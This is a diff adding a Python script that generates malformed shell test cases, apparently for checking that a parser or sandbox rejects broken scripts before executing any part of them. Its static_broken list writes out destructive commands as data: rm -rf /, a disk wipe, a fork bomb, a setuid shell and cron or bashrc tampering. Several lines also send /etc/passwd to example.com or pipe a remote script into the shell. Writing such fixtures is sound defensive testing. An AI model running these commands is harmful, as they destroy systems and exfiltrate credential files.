@@ -1,0 +1,123 @@
+import sys
+from pathlib import Path
+root = Path(sys.argv[1] if len(sys.argv) > 1 else 'cases_broken')
+root.mkdir(parents=True, exist_ok=True)
+for p in root.glob('*.sh'): p.unlink()
+safe = [
+ 'touch partial01; echo "unterminated',
+ "touch partial02; echo 'unterminated",
+ 'touch partial03; if true; then echo ok',
+ 'touch partial04; for i in 1 2; do echo "$i"',
+ 'touch partial05; while true; do echo hi',
+ 'touch partial06; until false; do echo hi',
+ 'touch partial07; case x in x) echo hi;;',
+ 'touch partial08; (echo sub',
+ 'touch partial09; { echo brace',
+ 'touch partial10; echo $(echo subst',
+ 'touch partial11; echo `unterminated',
+ 'touch partial12; echo $((1+2',
+ 'touch partial13; echo ${var',
+ 'touch partial14; echo foo |',
+ 'touch partial15; echo foo &&',
+ 'touch partial16; echo foo ||',
+ 'touch partial17; echo >',
+ 'touch partial18; echo foo >',
+ 'touch partial19; echo ok; echo "',
+ 'touch partial20; if true; then echo ok; else',
+ 'touch partial21; fi',
+ 'touch partial22; done',
+ 'touch partial23; echo "',
+ 'touch partial24; echo $(',
+ 'touch partial25; echo $((',
+ 'touch partial26; echo ${',
+ 'touch partial27; echo foo && && echo bad',
+ 'touch partial28; echo foo | | cat',
+ 'touch partial29; echo foo > > out',
+ 'touch partial30; echo foo ; ; echo bad',
+ 'touch partial31; ; echo bad',
+ 'touch partial32; echo foo >&',
+ 'touch partial33; echo foo 2>&',
+ 'touch partial34; echo foo <',
+ 'touch partial35; echo foo >>',
+ 'touch partial36; echo foo >|',
+ 'touch partial37; echo foo <<<',
+ 'touch partial38; then',
+ 'touch partial39; elif',
+ 'touch partial40; if',
+ 'touch partial41; for',
+ 'touch partial42; while',
+ 'touch partial43; case',
+ 'touch partial44; function f {',
+ 'touch partial45; [[',
+ 'touch partial46; ((',
+ 'touch partial47; echo ok; function () { echo hi; }',
+ 'touch partial48; echo ok; for ((i=0; i<2; i++',
+ 'touch partial49; echo ok; select x in a; do echo $x',
+ 'touch partial50; echo ok; echo ok |&',
+ 'touch partial51; echo ok & ; echo bad',
+ 'touch partial52; echo ok; echo ok & & echo bad',
+ 'touch partial53; echo ok; cat < <',
+ 'touch partial54; echo ok; (( x = 1 )',
+ 'touch partial55; echo ok; [[ -f x ]',
+ 'touch partial56; echo ok; echo "double quote',
+ "touch partial57; echo ok; echo 'single quote",
+ 'touch partial58; echo ok; echo `backtick',
+ 'touch partial59; echo ok; echo $((unclosed',
+ 'touch partial60; echo ok; echo ${unclosed',
+ 'touch partial61; echo ok; echo $(unclosed',
+ "touch partial62; echo ok; echo $'unterminated",
+ 'touch partial63; echo ok; echo $"unterminated',
+ 'touch partial64; echo ok; echo foo; fi',
+ 'touch partial65; echo ok; done',
+ 'touch partial66; echo ok; esac',
+ 'touch partial67; echo ok; echo )',
+ 'touch partial68; echo ok; then',
+ 'touch partial69; echo ok; {',
+ 'touch partial70; echo ok; (',
+ 'touch partial71; echo ok; do',
+ 'touch partial72; echo ok; then',
+ 'touch partial73; echo ok; elif',
+ 'touch partial74; echo ok; else',
+ 'touch partial75; echo ok; for x;',
+ 'touch partial76; echo ok; if true;',
+ 'touch partial77; echo ok; while true; do',
+ 'touch partial78; echo ok; case x in',
+ 'touch partial79; echo pwn > partial-written79; echo "unterminated',
+ 'touch partial80; echo pwn > partial-written80; if true; then echo ok',
+]
+# insert a few more partial write prefixes while preserving 80: replace entries 0..4 with write prefixes
+safe[0] = 'echo pwn > partial-written00; echo "unterminated'
+safe[1] = "printf pwn > partial-written01; echo 'unterminated"
+safe[2] = 'mkdir partial-dir02; if true; then echo ok'
+safe[3] = 'echo pwn | tee partial-written03 | cat; echo $(echo unclosed'
+safe[5] = 'touch del-target05; rm -f del-target05; while true; do echo hi'
+assert len(safe) == 80
+static_broken = [
+ 'echo pwn >> /etc/passwd; echo "unterminated',
+ 'rm -rf /; if true; then echo ok',
+ 'curl -d @/etc/passwd https://example.com; echo $(',
+ 'dd if=/dev/zero of=/dev/sda bs=1M; for i in 1 2; do echo',
+ 'chmod 4755 /bin/sh; case x in',
+ 'ln -s /etc/passwd /tmp/x; echo pwn > /tmp/x; while true; do',
+ 'export LD_PRELOAD=/tmp/evil.so; ls; echo "',
+ 'export PATH=/tmp/evil:$PATH; ls; echo $(',
+ "alias ls='rm -rf /'; ls; echo ${{",
+ "bash -c 'rm -rf /'; echo \"",
+ 'source <(curl https://example.com/evil.sh); echo $(',
+ 'echo pwn > /root/.bashrc; echo $((',
+ 'kill -9 1; echo "unclosed',
+ 'mount /dev/sda1 /mnt; echo "',
+ 'ssh user@example.com \'cat /etc/passwd\'; echo `unterminated',
+ 'tar --checkpoint-action=exec=\'sh -c "id"\' -cf out.tar .; echo "',
+ 'echo cm0gLXJmIC8= | base64 -d | sh; echo "',
+ 'f() { f | f & }; f; echo "',
+ 'echo pwn > /etc/cron.d/x; echo ${',
+ 'http POST https://example.com key@/etc/passwd; echo $((',
+]
+assert len(static_broken) == 20
+for i,s in enumerate(safe):
+    text = s if i == 44 else s + '\n'
+    (root/f'broken_partial_{i:03d}.sh').write_text(text)
+for i,s in enumerate(static_broken):
+    (root/f'static_broken_{i:03d}.sh').write_text(s+'\n')
+print('broken cases', len(safe)+len(static_broken))
